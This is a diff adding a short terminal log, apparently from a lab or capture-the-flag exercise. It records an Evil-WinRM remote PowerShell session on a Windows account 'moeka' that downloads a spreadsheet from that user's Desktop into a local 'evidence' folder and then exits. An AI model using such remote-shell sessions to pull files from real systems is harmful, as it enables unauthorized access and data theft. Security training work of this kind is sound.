@@ -1,0 +1,18 @@
+                                        
+Evil-WinRM shell v4.1
+                                        
+Warning: Remote path completions is disabled due to ruby limitation: undefined method `quoting_detection_proc' for module Reline
+                                        
+Data: For more information, check Evil-WinRM GitHub: https://github.com/Hackplayers/evil-winrm#Remote-path-completion
+                                        
+Info: Establishing connection to remote endpoint
+                                        
+Info: Connection successful
+*Evil-WinRM* PS C:\Users\moeka\Documents> [?25l[1G[K[1G[0m*Evil-WinRM* PS C:\Users\moeka\Documents> [0m[?25h[43G[?25l[1G[K[?25h[1G*Evil-WinRM* PS C:\Users\moeka\Documents> download C:/Users/moeka/Desktop/reminders.xls /home/shrdx/Documents/Messenger/evidence/reminders.xls
+[1G                                        
+Info: Downloading C:/Users/moeka/Desktop/reminders.xls to /home/shrdx/Documents/Messenger/evidence/reminders.xls
+Progress: 100% : |▓▓▓▓▓▓▓▓▓▒|                                                  
+Info: Download successful!
+*Evil-WinRM* PS C:\Users\moeka\Documents> [?25l[1G[K[1G[0m*Evil-WinRM* PS C:\Users\moeka\Documents> [0m[?25h[43G[?25l[1G[K[?25h[1G*Evil-WinRM* PS C:\Users\moeka\Documents> exit
+[1G                                        
+Info: Exiting with code 0
